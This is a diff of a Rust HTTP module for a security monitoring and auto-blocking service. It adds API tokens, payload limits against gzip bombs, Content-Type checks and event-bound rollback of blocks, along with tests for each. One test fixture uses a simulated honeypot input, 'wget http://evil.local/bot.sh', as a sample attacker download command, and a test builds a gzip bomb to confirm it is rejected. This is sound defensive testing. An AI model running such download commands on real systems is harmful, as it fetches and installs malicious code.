@@ -1,3 +1,4 @@
+use crate::ai::ollama::{TriagePriority, TriageVerdict, TriageVerdictStatus};
 use crate::detection::attack_ids::merge_techniques;
 use crate::detection::authority::{
     AuthorityDecision, AuthorityTier, EvidenceContext, ResponseAuthorityStore,
@@ -5,17 +6,20 @@ use crate::detection::authority::{
 use crate::detection::pir::PirStore;
 use crate::detection::policy::PolicyStore;
 use crate::detection::sigma::MultiSourceSigmaEngine;
+use crate::detection::sigma::SigmaMatch;
 use crate::detection::soar::{RollbackVerification, SoarBlocklist};
 use crate::domain::{NormalizedSecurityEvent, Severity, TelemetryPayload};
+use crate::ingest::auth::{require_admin_token, require_ingest_token, ApiAuth};
 use crate::ingest::correlator::{CorrelatedIncident, CrossSourceCorrelator};
 use crate::ingest::dedup::Deduplicator;
 use crate::ingest::queue::{Priority, PriorityAlertQueue};
 use crate::storage::metrics::EldredaMetrics;
 use crate::storage::sqlite::SqliteAuditStore;
 use axum::body::Bytes;
-use axum::extract::State;
+use axum::extract::{DefaultBodyLimit, State};
 use axum::http::header::{CONTENT_ENCODING, CONTENT_TYPE};
 use axum::http::{HeaderMap, StatusCode};
+use axum::middleware;
 use axum::routing::{get, post};
 use axum::{Json, Router};
 use chrono::Utc;
@@ -36,6 +40,35 @@ pub struct AppState {
     pub metrics: EldredaMetrics,
     pub soar_blocklist: SoarBlocklist,
     pub audit_store: SqliteAuditStore,
+    pub api_auth: ApiAuth,
+}
+
+/// Giới hạn body HTTP (đã nén) cho mọi route.
+pub const MAX_BODY_BYTES: usize = 2 * 1024 * 1024;
+/// Giới hạn dữ liệu sau giải nén Gzip (chống gzip bomb).
+pub const MAX_DECOMPRESSED_BYTES: u64 = 16 * 1024 * 1024;
+/// Số sự kiện tối đa trong một batch ingest.
+pub const MAX_EVENTS_PER_BATCH: usize = 5_000;
+
+type ApiError = (StatusCode, Json<serde_json::Value>);
+
+fn api_error(status: StatusCode, msg: impl Into<String>) -> ApiError {
+    (status, Json(serde_json::json!({ "error": msg.into() })))
+}
+
+/// So khớp media type của `Content-Type` (bỏ qua tham số như `; charset=utf-8`).
+fn content_type_is(headers: &HeaderMap, allowed: &[&str]) -> bool {
+    headers
+        .get(CONTENT_TYPE)
+        .and_then(|v| v.to_str().ok())
+        .map(|v| {
+            v.split(';')
+                .next()
+                .unwrap_or("")
+                .trim()
+                .to_ascii_lowercase()
+        })
+        .is_some_and(|media| allowed.contains(&media.as_str()))
 }
 
 #[derive(Debug, Serialize, Deserialize)]
@@ -67,6 +100,8 @@ pub struct StatsResponse {
     pub total_deduplicated: u64,
     pub dedup_reduction_pct: f64,
     pub pending_in_queue: usize,
+    #[serde(default)]
+    pub queue_dropped: u64,
 }
 
 /// **TODO #3 của bạn:** Giải nén Gzip (nếu Fluent Bit gửi `Content-Encoding: gzip`) và parse JSON thành danh sách sự kiện OCSF.
@@ -79,29 +114,92 @@ pub struct StatsResponse {
 pub fn decode_ingest_body(
     headers: &HeaderMap,
     body: &[u8],
-) -> Result<Vec<NormalizedSecurityEvent>, String> {
+) -> Result<Vec<NormalizedSecurityEvent>, ApiError> {
     let is_gzip = headers
         .get(CONTENT_ENCODING)
         .and_then(|v| v.to_str().ok())
         .is_some_and(|v| v.eq_ignore_ascii_case("gzip"));
     let mut decompressed = Vec::new();
     let raw_slice: &[u8] = if is_gzip {
+        // Đọc tối đa LIMIT + 1 byte: vượt ngưỡng nghĩa là gzip bomb hoặc batch quá lớn.
         GzDecoder::new(body)
+            .take(MAX_DECOMPRESSED_BYTES + 1)
             .read_to_end(&mut decompressed)
-            .map_err(|e| format!("Lỗi giải nén Gzip: {e}"))?;
+            .map_err(|e| api_error(StatusCode::BAD_REQUEST, format!("Lỗi giải nén Gzip: {e}")))?;
+        if decompressed.len() as u64 > MAX_DECOMPRESSED_BYTES {
+            return Err(api_error(
+                StatusCode::PAYLOAD_TOO_LARGE,
+                format!("Dữ liệu sau giải nén vượt {MAX_DECOMPRESSED_BYTES} byte"),
+            ));
+        }
         &decompressed
     } else {
         body
     };
-    let val: serde_json::Value =
-        serde_json::from_slice(raw_slice).map_err(|e| format!("JSON không hợp lệ: {e}"))?;
-    if val.is_array() {
-        serde_json::from_value::<Vec<NormalizedSecurityEvent>>(val)
-            .map_err(|e| format!("Lỗi schema mảng OCSF: {e}"))
+    let val: serde_json::Value = serde_json::from_slice(raw_slice)
+        .map_err(|e| api_error(StatusCode::BAD_REQUEST, format!("JSON không hợp lệ: {e}")))?;
+    if let Some(items) = val.as_array() {
+        if items.len() > MAX_EVENTS_PER_BATCH {
+            return Err(api_error(
+                StatusCode::PAYLOAD_TOO_LARGE,
+                format!(
+                    "Batch có {} sự kiện, tối đa {MAX_EVENTS_PER_BATCH}",
+                    items.len()
+                ),
+            ));
+        }
+        serde_json::from_value::<Vec<NormalizedSecurityEvent>>(val).map_err(|e| {
+            api_error(
+                StatusCode::BAD_REQUEST,
+                format!("Lỗi schema mảng OCSF: {e}"),
+            )
+        })
     } else {
-        let single = serde_json::from_value::<NormalizedSecurityEvent>(val)
-            .map_err(|e| format!("Lỗi schema sự kiện OCSF: {e}"))?;
+        let single = serde_json::from_value::<NormalizedSecurityEvent>(val).map_err(|e| {
+            api_error(
+                StatusCode::BAD_REQUEST,
+                format!("Lỗi schema sự kiện OCSF: {e}"),
+            )
+        })?;
         Ok(vec![single])
+    }
+}
+
+/// Bản ghi audit tất định cho một lệnh chặn AUTO_EXECUTE (TSRO accountability):
+/// mọi lệnh chặn đều có một dòng trong `audit_verdicts` mà HITL override có thể đối chiếu.
+fn auto_block_verdict(
+    event: &NormalizedSecurityEvent,
+    matches: &[SigmaMatch],
+    priority: Priority,
+    target_ip: &str,
+    ttl_secs: i64,
+) -> TriageVerdict {
+    let titles: Vec<String> = matches.iter().map(|m| m.title.clone()).collect();
+    TriageVerdict {
+        event_id: event.event_id.clone(),
+        verdict: TriageVerdictStatus::TruePositive,
+        priority: match priority {
+            Priority::P0Critical => TriagePriority::Critical,
+            Priority::P1High => TriagePriority::High,
+            Priority::P2Normal => TriagePriority::Medium,
+        },
+        confidence_score: 1.0,
+        mitre_technique: matches
+            .iter()
+            .map(|m| m.mitre_technique.as_str())
+            .collect::<Vec<_>>()
+            .join(","),
+        summary: format!(
+            "TSRO AUTO_EXECUTE: deny {target_ip} trong {ttl_secs}s ({})",
+            titles.join("; ")
+        ),
+        key_evidence: titles,
+        recommended_action:
+            "Kiểm tra; nếu là false positive: POST /api/v1/hitl/override kèm event_id và rollback_ip"
+                .to_string(),
+        tier_resolved: "tsro_auto_execute".to_string(),
+        pii_masked: false,
+        latency_ms: 0.0,
     }
 }
 
@@ -121,6 +219,7 @@ async fn stats_handler(State(state): State<Arc<AppState>>) -> Json<StatsResponse
         total_deduplicated: state.deduplicator.total_deduplicated(),
         dedup_reduction_pct: (state.deduplicator.reduction_rate() * 100.0).round() / 100.0,
         pending_in_queue: state.queue.len(),
+        queue_dropped: state.queue.dropped(),
     })
 }
 
@@ -145,8 +244,18 @@ async fn metrics_handler(
 
 async fn reload_policy_handler(
     State(state): State<Arc<AppState>>,
+    headers: HeaderMap,
     body: String,
 ) -> (StatusCode, Json<serde_json::Value>) {
+    if !content_type_is(
+        &headers,
+        &["application/yaml", "application/x-yaml", "text/yaml"],
+    ) {
+        return api_error(
+            StatusCode::UNSUPPORTED_MEDIA_TYPE,
+            "Content-Type phải là application/yaml",
+        );
+    }
     match state.policy_store.reload_from_yaml(&body) {
         Ok(()) => {
             let current = state.policy_store.current();
@@ -174,13 +283,15 @@ async fn ingest_handler(
     State(state): State<Arc<AppState>>,
     headers: HeaderMap,
     body: Bytes,
-) -> Result<Json<IngestResponse>, (StatusCode, Json<serde_json::Value>)> {
-    let events = decode_ingest_body(&headers, &body).map_err(|err| {
-        (
-            StatusCode::BAD_REQUEST,
-            Json(serde_json::json!({ "error": err })),
-        )
-    })?;
+) -> Result<Json<IngestResponse>, ApiError> {
+    if !content_type_is(&headers, &["application/json"]) {
+        return Err(api_error(
+            StatusCode::UNSUPPORTED_MEDIA_TYPE,
+            "Content-Type phải là application/json",
+        ));
+    }
+    let events = decode_ingest_body(&headers, &body)?;
+    let mut blocklist_changed = false;
 
     let policy = state.policy_store.current();
     let pirs = state.pir_store.current();
@@ -271,21 +382,47 @@ async fn ingest_handler(
                 });
                 if decision.authority_tier == AuthorityTier::AutoExecute {
                     let ttl_secs = decision.allowed_ttl_secs.unwrap_or(900);
-                    let _ = state.soar_blocklist.block_ip(
+                    // Đồng hồ của lệnh chặn là đồng hồ server, KHÔNG phải event.timestamp do sensor gửi
+                    // (timestamp tương lai từng xóa được mọi block đang hiệu lực).
+                    match state.soar_blocklist.block_ip_for_event(
                         target_ip,
                         block_reason,
                         &matches[0].rule_id,
+                        &event.event_id,
                         ttl_secs,
-                        event.timestamp,
+                        Utc::now(),
                         &policy,
-                    );
+                    ) {
+                        Ok(true) => {
+                            blocklist_changed = true;
+                            let verdict =
+                                auto_block_verdict(&event, &matches, priority, target_ip, ttl_secs);
+                            if let Err(err) = state.audit_store.record_verdict(&event, &verdict) {
+                                eprintln!("[AUDIT] Không ghi được lệnh chặn {target_ip}: {err}");
+                            }
+                        }
+                        Ok(false) => {}
+                        Err(err) => eprintln!("[SOAR] Không chặn được {target_ip}: {err}"),
+                    }
                 }
                 authority_decisions.push(decision);
             }
         }
 
-        state.queue.enqueue(priority, event, matches, incident);
-        enqueued += 1;
+        if state
+            .queue
+            .enqueue(priority, event, matches, incident)
+            .is_some()
+        {
+            enqueued += 1;
+        }
+    }
+
+    // Ghi waf_blocklist.conf đúng 1 lần cho cả batch.
+    if blocklist_changed {
+        if let Err(err) = state.soar_blocklist.sync_nginx_file(Utc::now()) {
+            eprintln!("[SOAR] Không ghi được waf_blocklist.conf: {err}");
+        }
     }
 
     Ok(Json(IngestResponse {
@@ -302,10 +439,40 @@ async fn hitl_override_handler(
     State(state): State<Arc<AppState>>,
     Json(req): Json<HitlOverrideRequest>,
 ) -> (StatusCode, Json<serde_json::Value>) {
+    let now = Utc::now();
+    let wants_rollback = matches!(req.new_verdict.as_str(), "FALSE_POSITIVE" | "BENIGN_PROBE");
+
+    // Rollback chỉ hợp lệ cho đúng lệnh chặn do chính event_id này gây ra.
+    if let (true, Some(ip)) = (wants_rollback, req.rollback_ip.as_deref()) {
+        match state.soar_blocklist.source_event_of(ip, now) {
+            Some(source) if source == req.event_id => {}
+            Some(_) => {
+                return api_error(
+                    StatusCode::CONFLICT,
+                    format!(
+                        "{ip} bị chặn bởi một sự kiện khác, không phải {}",
+                        req.event_id
+                    ),
+                );
+            }
+            None => {
+                return api_error(
+                    StatusCode::NOT_FOUND,
+                    format!("{ip} không có lệnh chặn nào đang hiệu lực"),
+                );
+            }
+        }
+    }
+
+    // Ghi override vào audit; kèm rollback_ip trong ghi chú để lưu vết hành động gỡ chặn.
+    let audit_note = match (wants_rollback, req.rollback_ip.as_deref()) {
+        (true, Some(ip)) => format!("{} | rollback_ip={ip}", req.note),
+        _ => req.note.clone(),
+    };
     let rows_updated =
         match state
             .audit_store
-            .apply_analyst_override(&req.event_id, &req.new_verdict, &req.note)
+            .apply_analyst_override(&req.event_id, &req.new_verdict, &audit_note)
         {
             Ok(n) => n,
             Err(err) => {
@@ -315,9 +482,15 @@ async fn hitl_override_handler(
                 );
             }
         };
+    if rows_updated == 0 {
+        return api_error(
+            StatusCode::NOT_FOUND,
+            format!("event_id {} không có trong audit_verdicts", req.event_id),
+        );
+    }
 
     let mut rollback: Option<RollbackVerification> = None;
-    if matches!(req.new_verdict.as_str(), "FALSE_POSITIVE" | "BENIGN_PROBE") {
+    if wants_rollback {
         if let Some(ref ip) = req.rollback_ip {
             let reason = format!("HITL Override {}: {}", req.new_verdict, req.note);
             match state.soar_blocklist.unblock_ip(ip, &reason, Utc::now()) {
@@ -361,14 +534,29 @@ async fn soar_blocklist_handler(State(state): State<Arc<AppState>>) -> Json<serd
 
 /// Khởi tạo bộ định tuyến HTTP của Eldreda Core (`/health`, `/metrics`, `/api/v1/stats`, `/api/v1/soar/blocklist`, `/api/v1/policies/reload`, `/api/v1/hitl/override`, `/api/v1/ingest`).
 pub fn build_router(state: Arc<AppState>) -> Router {
-    Router::new()
-        .route("/health", get(health_handler))
-        .route("/metrics", get(metrics_handler))
+    // P3 sensor / log shipper: chỉ được gửi telemetry.
+    let sensor_routes = Router::new()
+        .route("/api/v1/ingest", post(ingest_handler))
+        .route_layer(middleware::from_fn_with_state(
+            Arc::clone(&state),
+            require_ingest_token,
+        ));
+    // P4 Analyst / P5 Admin: đọc trạng thái, HITL override, hot-reload policy.
+    let admin_routes = Router::new()
         .route("/api/v1/stats", get(stats_handler))
         .route("/api/v1/soar/blocklist", get(soar_blocklist_handler))
         .route("/api/v1/policies/reload", post(reload_policy_handler))
         .route("/api/v1/hitl/override", post(hitl_override_handler))
-        .route("/api/v1/ingest", post(ingest_handler))
+        .route_layer(middleware::from_fn_with_state(
+            Arc::clone(&state),
+            require_admin_token,
+        ));
+    Router::new()
+        .route("/health", get(health_handler))
+        .route("/metrics", get(metrics_handler))
+        .merge(sensor_routes)
+        .merge(admin_routes)
+        .layer(DefaultBodyLimit::max(MAX_BODY_BYTES))
         .with_state(state)
 }
 
@@ -409,8 +597,14 @@ mod tests {
             soar_blocklist: SoarBlocklist::new(None),
             audit_store: SqliteAuditStore::open_in_memory()
                 .expect("Phải tạo được SQLite in-memory"),
+            api_auth: ApiAuth::new(TEST_INGEST_TOKEN, TEST_ADMIN_TOKEN).unwrap(),
         })
     }
+
+    const TEST_INGEST_TOKEN: &str = "test-ingest-token-0123456789abcdef01234567";
+    const TEST_ADMIN_TOKEN: &str = "test-admin-token-0123456789abcdef012345678";
+    const INGEST_AUTH: &str = "Bearer test-ingest-token-0123456789abcdef01234567";
+    const ADMIN_AUTH: &str = "Bearer test-admin-token-0123456789abcdef012345678";
 
     #[tokio::test]
     async fn test_api_health_endpoint_ok() {
@@ -452,6 +646,8 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/policies/reload")
+                    .header("authorization", ADMIN_AUTH)
+                    .header("content-type", "application/yaml")
                     .body(Body::from(evil_yaml))
                     .unwrap(),
             )
@@ -478,6 +674,8 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/policies/reload")
+                    .header("authorization", ADMIN_AUTH)
+                    .header("content-type", "application/yaml")
                     .body(Body::from(good_yaml))
                     .unwrap(),
             )
@@ -542,6 +740,7 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/ingest")
+                    .header("authorization", INGEST_AUTH)
                     .header("content-encoding", "gzip")
                     .header("content-type", "application/json")
                     .body(Body::from(compressed))
@@ -584,7 +783,7 @@ max_failed_logons_threshold: 5
             severity: Severity::Critical,
             payload: TelemetryPayload::CowrieHoneypot(crate::domain::CowrieEvent {
                 host: "COWRIE-01".to_string(),
-                src_ip: "172.28.0.99".to_string(),
+                src_ip: "198.51.100.99".to_string(),
                 eventid: "cowrie.command.input".to_string(),
                 session: "sess-api-01".to_string(),
                 username: Some("root".to_string()),
@@ -597,6 +796,7 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/ingest")
+                    .header("authorization", INGEST_AUTH)
                     .header("content-type", "application/json")
                     .body(Body::from(serde_json::to_vec(&cowrie_evt).unwrap()))
                     .unwrap(),
@@ -609,6 +809,7 @@ max_failed_logons_threshold: 5
             .oneshot(
                 Request::builder()
                     .uri("/api/v1/soar/blocklist")
+                    .header("authorization", ADMIN_AUTH)
                     .body(Body::empty())
                     .unwrap(),
             )
@@ -621,7 +822,7 @@ max_failed_logons_threshold: 5
         assert!(json["nginx_deny_conf"]
             .as_str()
             .unwrap()
-            .contains("deny 172.28.0.99;"));
+            .contains("deny 198.51.100.99;"));
     }
 
     #[tokio::test]
@@ -635,7 +836,7 @@ max_failed_logons_threshold: 5
             severity: Severity::Critical,
             payload: TelemetryPayload::CowrieHoneypot(crate::domain::CowrieEvent {
                 host: "COWRIE-01".to_string(),
-                src_ip: "172.28.0.99".to_string(),
+                src_ip: "198.51.100.99".to_string(),
                 eventid: "cowrie.command.input".to_string(),
                 session: "sess-rollback-01".to_string(),
                 username: Some("root".to_string()),
@@ -648,6 +849,7 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/ingest")
+                    .header("authorization", INGEST_AUTH)
                     .header("content-type", "application/json")
                     .body(Body::from(serde_json::to_vec(&cowrie_evt).unwrap()))
                     .unwrap(),
@@ -667,13 +869,14 @@ max_failed_logons_threshold: 5
             event_id: "evt-api-rollback-01".to_string(),
             new_verdict: "FALSE_POSITIVE".to_string(),
             note: "Approved redteam drill".to_string(),
-            rollback_ip: Some("172.28.0.99".to_string()),
+            rollback_ip: Some("198.51.100.99".to_string()),
         };
         let hitl_resp = build_router(Arc::clone(&state))
             .oneshot(
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/hitl/override")
+                    .header("authorization", ADMIN_AUTH)
                     .header("content-type", "application/json")
                     .body(Body::from(serde_json::to_vec(&override_req).unwrap()))
                     .unwrap(),
@@ -690,6 +893,7 @@ max_failed_logons_threshold: 5
             .oneshot(
                 Request::builder()
                     .uri("/api/v1/soar/blocklist")
+                    .header("authorization", ADMIN_AUTH)
                     .body(Body::empty())
                     .unwrap(),
             )
@@ -724,6 +928,7 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/ingest")
+                    .header("authorization", INGEST_AUTH)
                     .header("content-type", "application/json")
                     .body(Body::from(
                         serde_json::to_vec(&internal_cowrie_evt).unwrap(),
@@ -745,6 +950,7 @@ max_failed_logons_threshold: 5
             .oneshot(
                 Request::builder()
                     .uri("/api/v1/soar/blocklist")
+                    .header("authorization", ADMIN_AUTH)
                     .body(Body::empty())
                     .unwrap(),
             )
@@ -755,6 +961,289 @@ max_failed_logons_threshold: 5
         assert_eq!(block_json["active_count"], 0);
     }
 
+    /// Gửi request tới router và trả về (status, JSON body).
+    async fn send(
+        state: &Arc<AppState>,
+        method: &str,
+        uri: &str,
+        headers: &[(&str, &str)],
+        body: Vec<u8>,
+    ) -> (StatusCode, serde_json::Value) {
+        let mut builder = Request::builder().method(method).uri(uri);
+        for (k, v) in headers {
+            builder = builder.header(*k, *v);
+        }
+        let resp = build_router(Arc::clone(state))
+            .oneshot(builder.body(Body::from(body)).unwrap())
+            .await
+            .unwrap();
+        let status = resp.status();
+        let bytes = resp.into_body().collect().await.unwrap().to_bytes();
+        (
+            status,
+            serde_json::from_slice(&bytes).unwrap_or(serde_json::Value::Null),
+        )
+    }
+
+    fn cowrie_json(event_id: &str, src_ip: &str, timestamp: &str) -> serde_json::Value {
+        serde_json::json!({
+            "event_id": event_id,
+            "timestamp": timestamp,
+            "host": "COWRIE-HONEYPOT-01",
+            "severity": "CRITICAL",
+            "payload": {
+                "source_type": "CowrieHoneypot",
+                "data": {
+                    "host": "COWRIE-HONEYPOT-01",
+                    "src_ip": src_ip,
+                    "eventid": "cowrie.command.input",
+                    "session": format!("sess-{event_id}"),
+                    "username": "root",
+                    "input": "wget http://evil.local/bot.sh"
+                }
+            }
+        })
+    }
+
+    async fn ingest_as_sensor(state: &Arc<AppState>, body: serde_json::Value) -> StatusCode {
+        let headers = [
+            ("authorization", INGEST_AUTH),
+            ("content-type", "application/json"),
+        ];
+        send(
+            state,
+            "POST",
+            "/api/v1/ingest",
+            &headers,
+            serde_json::to_vec(&body).unwrap(),
+        )
+        .await
+        .0
+    }
+
+    async fn override_as_admin(
+        state: &Arc<AppState>,
+        event_id: &str,
+        rollback_ip: &str,
+    ) -> (StatusCode, serde_json::Value) {
+        let req = HitlOverrideRequest {
+            event_id: event_id.to_string(),
+            new_verdict: "FALSE_POSITIVE".to_string(),
+            note: "test".to_string(),
+            rollback_ip: Some(rollback_ip.to_string()),
+        };
+        let headers = [
+            ("authorization", ADMIN_AUTH),
+            ("content-type", "application/json"),
+        ];
+        send(
+            state,
+            "POST",
+            "/api/v1/hitl/override",
+            &headers,
+            serde_json::to_vec(&req).unwrap(),
+        )
+        .await
+    }
+
+    #[tokio::test]
+    async fn test_api_requires_tokens_and_separates_sensor_from_admin() {
+        let state = make_test_state();
+        let evt = serde_json::to_vec(&cowrie_json(
+            "evt-auth",
+            "198.51.100.99",
+            &Utc::now().to_rfc3339(),
+        ))
+        .unwrap();
+        let json = ("content-type", "application/json");
+
+        let (status, _) = send(&state, "POST", "/api/v1/ingest", &[json], evt.clone()).await;
+        assert_eq!(
+            status,
+            StatusCode::UNAUTHORIZED,
+            "Ingest không token phải bị từ chối"
+        );
+
+        let sensor = ("authorization", INGEST_AUTH);
+        for (method, uri) in [
+            ("GET", "/api/v1/soar/blocklist"),
+            ("GET", "/api/v1/stats"),
+            ("POST", "/api/v1/hitl/override"),
+            ("POST", "/api/v1/policies/reload"),
+        ] {
+            let (status, _) = send(&state, method, uri, &[sensor, json], Vec::new()).await;
+            assert_eq!(
+                status,
+                StatusCode::UNAUTHORIZED,
+                "Sensor token không được gọi {uri}"
+            );
+        }
+
+        // /health và /metrics vẫn mở cho Prometheus
+        assert_eq!(
+            send(&state, "GET", "/health", &[], Vec::new()).await.0,
+            StatusCode::OK
+        );
+        assert_eq!(
+            send(&state, "GET", "/metrics", &[], Vec::new()).await.0,
+            StatusCode::OK
+        );
+    }
+
+    #[tokio::test]
+    async fn test_api_rejects_cross_site_text_plain_post() {
+        // Trình duyệt chỉ gửi được "simple request" text/plain không kèm Authorization;
+        // kể cả khi có token, text/plain vẫn bị 415.
+        let state = make_test_state();
+        let evt = serde_json::to_vec(&cowrie_json(
+            "evt-ct",
+            "198.51.100.99",
+            &Utc::now().to_rfc3339(),
+        ))
+        .unwrap();
+        let headers = [
+            ("authorization", INGEST_AUTH),
+            ("content-type", "text/plain"),
+        ];
+        let (status, _) = send(&state, "POST", "/api/v1/ingest", &headers, evt).await;
+        assert_eq!(status, StatusCode::UNSUPPORTED_MEDIA_TYPE);
+
+        let headers = [
+            ("authorization", ADMIN_AUTH),
+            ("content-type", "text/plain"),
+        ];
+        let (status, _) = send(
+            &state,
+            "POST",
+            "/api/v1/policies/reload",
+            &headers,
+            b"version: x".to_vec(),
+        )
+        .await;
+        assert_eq!(status, StatusCode::UNSUPPORTED_MEDIA_TYPE);
+    }
+
+    #[tokio::test]
+    async fn test_api_hitl_rollback_must_match_the_blocking_event() {
+        let state = make_test_state();
+        let now = Utc::now().to_rfc3339();
+        assert_eq!(
+            ingest_as_sensor(&state, cowrie_json("evt-block-a", "198.51.100.77", &now)).await,
+            StatusCode::OK
+        );
+
+        // event_id bịa đặt: không có lệnh chặn nào thuộc về nó -> 409, IP vẫn bị chặn
+        let (status, _) = override_as_admin(&state, "evt-fabricated", "198.51.100.77").await;
+        assert_eq!(status, StatusCode::CONFLICT);
+        // IP chưa từng bị chặn -> 404
+        let (status, _) = override_as_admin(&state, "evt-block-a", "198.51.100.200").await;
+        assert_eq!(status, StatusCode::NOT_FOUND);
+        assert!(state.soar_blocklist.is_blocked("198.51.100.77", Utc::now()));
+
+        // Đúng event đã gây ra lệnh chặn -> gỡ được, và audit ghi lại rollback_ip
+        let (status, body) = override_as_admin(&state, "evt-block-a", "198.51.100.77").await;
+        assert_eq!(status, StatusCode::OK);
+        assert_eq!(body["rollback"]["still_blocked_after_rollback"], false);
+        let rows = state.audit_store.fetch_all().unwrap();
+        assert_eq!(rows.len(), 1);
+        assert_eq!(rows[0].tier_resolved, "tsro_auto_execute");
+        assert_eq!(rows[0].analyst_override.as_deref(), Some("FALSE_POSITIVE"));
+        assert!(rows[0]
+            .analyst_note
+            .as_deref()
+            .unwrap()
+            .contains("rollback_ip=198.51.100.77"));
+    }
+
+    #[tokio::test]
+    async fn test_api_future_timestamp_cannot_purge_active_blocks() {
+        let state = make_test_state();
+        let now = Utc::now().to_rfc3339();
+        assert_eq!(
+            ingest_as_sensor(&state, cowrie_json("evt-real", "198.51.100.11", &now)).await,
+            StatusCode::OK
+        );
+        assert_eq!(
+            ingest_as_sensor(
+                &state,
+                cowrie_json("evt-future", "198.51.100.12", "2099-12-31T23:59:59Z")
+            )
+            .await,
+            StatusCode::OK
+        );
+        let active = state.soar_blocklist.active_blocks(Utc::now());
+        assert_eq!(active.len(), 2, "Block cũ phải còn nguyên");
+        for entry in active {
+            assert!(
+                entry.expires_at <= Utc::now() + Duration::seconds(3600),
+                "TTL theo đồng hồ server"
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn test_worker_drains_queue_and_keeps_auto_block_audit_row() {
+        let state = make_test_state();
+        let now = Utc::now().to_rfc3339();
+        // 1) Cowrie từ dmz -> AUTO_EXECUTE + dòng audit tsro_auto_execute
+        assert_eq!(
+            ingest_as_sensor(&state, cowrie_json("evt-w-cowrie", "198.51.100.99", &now)).await,
+            StatusCode::OK
+        );
+        // 2) Đăng nhập bình thường, không khớp Sigma -> vào queue nhưng không ghi audit
+        assert_eq!(
+            ingest_as_sensor(&state, wazuh_logon_on_erp(&[])).await,
+            StatusCode::OK
+        );
+        assert_eq!(state.queue.len(), 2);
+
+        let stats = crate::ingest::worker::drain_queue_once(&state, 100);
+        assert_eq!(stats.processed, 2);
+        assert!(state.queue.is_empty(), "Worker phải xả hết queue");
+
+        let rows = state.audit_store.fetch_all().unwrap();
+        assert_eq!(rows.len(), 1, "Chỉ alert có bằng chứng mới được ghi audit");
+        assert_eq!(rows[0].event_id, "evt-w-cowrie");
+        assert_eq!(
+            rows[0].tier_resolved, "tsro_auto_execute",
+            "Worker không được ghi đè dòng audit của lệnh chặn"
+        );
+    }
+
+    #[tokio::test]
+    async fn test_api_rejects_gzip_bomb_and_oversized_batch() {
+        let state = make_test_state();
+        let headers = [
+            ("authorization", INGEST_AUTH),
+            ("content-type", "application/json"),
+            ("content-encoding", "gzip"),
+        ];
+        // ~20 MiB khoảng trắng nén còn vài chục KiB
+        let mut encoder = GzEncoder::new(Vec::new(), Compression::best());
+        encoder.write_all(&vec![b' '; 20 * 1024 * 1024]).unwrap();
+        let bomb = encoder.finish().unwrap();
+        assert!(bomb.len() < 100 * 1024);
+        let (status, _) = send(&state, "POST", "/api/v1/ingest", &headers, bomb).await;
+        assert_eq!(status, StatusCode::PAYLOAD_TOO_LARGE);
+
+        let too_many: Vec<serde_json::Value> = (0..MAX_EVENTS_PER_BATCH + 1)
+            .map(|i| serde_json::json!({ "i": i }))
+            .collect();
+        let mut encoder = GzEncoder::new(Vec::new(), Compression::default());
+        encoder
+            .write_all(&serde_json::to_vec(&too_many).unwrap())
+            .unwrap();
+        let (status, _) = send(
+            &state,
+            "POST",
+            "/api/v1/ingest",
+            &headers,
+            encoder.finish().unwrap(),
+        )
+        .await;
+        assert_eq!(status, StatusCode::PAYLOAD_TOO_LARGE);
+    }
+
     /// Gửi 1 sự kiện JSON giống hệt payload của bridge `configs/wazuh/custom-eldreda.py`.
     async fn ingest_bridge_json(state: &Arc<AppState>, body: serde_json::Value) -> IngestResponse {
         let resp = build_router(Arc::clone(state))
@@ -762,6 +1251,7 @@ max_failed_logons_threshold: 5
                 Request::builder()
                     .method("POST")
                     .uri("/api/v1/ingest")
+                    .header("authorization", INGEST_AUTH)
                     .header("content-type", "application/json")
                     .body(Body::from(serde_json::to_vec(&body).unwrap()))
                     .unwrap(),
